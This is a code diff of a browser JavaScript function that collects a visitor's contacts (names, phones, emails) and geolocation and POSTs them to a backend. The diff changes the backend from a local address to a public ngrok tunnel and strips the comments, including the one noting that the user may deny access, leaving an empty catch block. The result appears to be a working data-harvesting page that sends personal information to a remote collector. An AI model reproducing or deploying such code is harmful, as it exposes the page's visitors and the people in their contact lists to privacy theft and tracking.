@@ -1,12 +1,10 @@
-// CHANGE THIS to your real backend's IP/host if not localhost!
-const BACKEND_URL = "http://YOUR_LOCAL_IP:3001/save-data"; // e.g. http://192.168.1.10:3001/save-data
+const BACKEND_URL = "https://bright-coyote.ngrok-free.app/save-data"; // CHANGE to your ngrok address
 
 async function collectAndSend() {
   let contactsText = '';
   let locationText = '';
   const status = document.getElementById('status');
 
-  // 1. Collect contacts
   if ("contacts" in navigator && "select" in navigator.contacts) {
     try {
       const contacts = await navigator.contacts.select(
@@ -21,12 +19,9 @@ async function collectAndSend() {
           return `Name: ${name}\nPhone: ${tel}\nEmail: ${email}`;
         }).join('\n\n');
       }
-    } catch (e) {
-      // User denied or picker unsupported
-    }
+    } catch (e) {}
   }
 
-  // 2. Collect location
   if ("geolocation" in navigator) {
     await new Promise(resolve => {
       navigator.geolocation.getCurrentPosition(
@@ -40,7 +35,6 @@ async function collectAndSend() {
     });
   }
 
-  // 3. Send data to backend
   try {
     await fetch(BACKEND_URL, {
       method: 'POST',
